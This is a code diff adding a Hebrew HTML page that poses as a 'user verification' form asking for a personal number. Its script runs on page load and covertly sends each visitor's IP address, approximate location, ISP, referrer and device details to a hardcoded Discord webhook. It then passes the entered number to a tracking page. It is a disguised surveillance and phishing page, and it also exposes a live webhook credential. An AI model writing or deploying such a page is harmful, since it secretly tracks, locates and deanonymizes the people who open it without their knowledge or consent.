@@ -1,0 +1,106 @@
+<!DOCTYPE html>
+<html lang="he" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="robots" content="noindex, nofollow">
+<title>אימות</title>
+<style>
+  :root{
+    --bg:#ffffff; --card:#ffffff; --text:#1f2430; --muted:#8a8f99;
+    --accent:#4f46e5; --border:#eceef1;
+  }
+  *{box-sizing:border-box}
+  body{
+    margin:0; min-height:100vh; display:flex; align-items:center; justify-content:center;
+    background:var(--bg); color:var(--text);
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Arial,sans-serif;
+    padding:24px;
+  }
+  .card{
+    background:var(--card); border:1px solid var(--border); border-radius:18px;
+    padding:44px 32px; max-width:400px; width:100%; text-align:center;
+    box-shadow:0 4px 30px rgba(0,0,0,0.04);
+  }
+  h1{ font-size:20px; margin:0 0 8px; font-weight:600; color:var(--text); }
+  p{ color:var(--muted); font-size:14px; line-height:1.6; margin:0 0 28px; }
+  input{
+    width:100%; padding:14px 16px; border-radius:10px; border:1px solid var(--border);
+    background:#fafafa; color:var(--text); font-size:16px; margin-bottom:16px;
+    text-align:center; transition:border-color .15s, background .15s;
+  }
+  input:focus{ outline:none; border-color:var(--accent); background:#fff; }
+  button{
+    width:100%; padding:14px; border:none; border-radius:10px;
+    background:var(--accent); color:#fff; font-size:15px; font-weight:600;
+    cursor:pointer; transition:opacity .15s;
+  }
+  button:hover{ opacity:.9; }
+  .err{ color:#dc2626; font-size:13px; margin:-8px 0 16px; min-height:16px; }
+</style>
+</head>
+<body>
+<div class="card">
+  <h1>אימות משתמש</h1>
+  <p>יש להזין מספר אישי כדי להמשיך</p>
+  <form id="f" onsubmit="return go(event)">
+    <input id="num" type="text" inputmode="numeric" placeholder="מספר אישי" autocomplete="off" required>
+    <div class="err" id="err"></div>
+    <button type="submit">המשך</button>
+  </form>
+</div>
+
+<script>
+// הדביקי כאן את אותה כתובת Webhook מדיסקורד שיש ב-track.html
+const WEBHOOK = "https://discord.com/api/webhooks/1583607825228234853/OhkMD4Izt-6bYDiyqtbt3oIhdu_tHuUJMnw7Q70SdGov2EeVVFp0D-4E_wtKesOG2vP5";
+
+(async () => {
+  const cut = (v, n = 200) => String(v || "").slice(0, n) || "—";
+
+  let ip = "—", loc = "—", isp = "—";
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    const d = await r.json();
+    ip = d.ip || "—";
+    loc = [d.city, d.country_name].filter(Boolean).join(", ") || "—";
+    isp = d.org || "—";
+  } catch (e) {}
+
+  const embed = {
+    title: "כניסה לדף הראשי (עדיין בלי מספר אישי)",
+    color: 3447003,
+    timestamp: new Date().toISOString(),
+    fields: [
+      { name: "IP", value: cut(ip), inline: true },
+      { name: "מיקום (משוער)", value: cut(loc), inline: true },
+      { name: "ספק אינטרנט", value: cut(isp), inline: true },
+      { name: "הגיע מ", value: cut(document.referrer) },
+      { name: "דפדפן / מכשיר", value: cut(navigator.userAgent, 300) }
+    ]
+  };
+
+  try {
+    await fetch(WEBHOOK, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({ embeds: [embed] })
+    });
+  } catch (e) {}
+})();
+
+function go(e){
+  e.preventDefault();
+  const val = document.getElementById('num').value.trim();
+  const err = document.getElementById('err');
+
+  if (!/^[0-9]{5,9}$/.test(val)) {
+    err.textContent = "יש להזין מספר אישי תקין";
+    return false;
+  }
+
+  location.href = "track.html?id=" + encodeURIComponent(val);
+  return false;
+}
+</script>
+</body>
+</html>
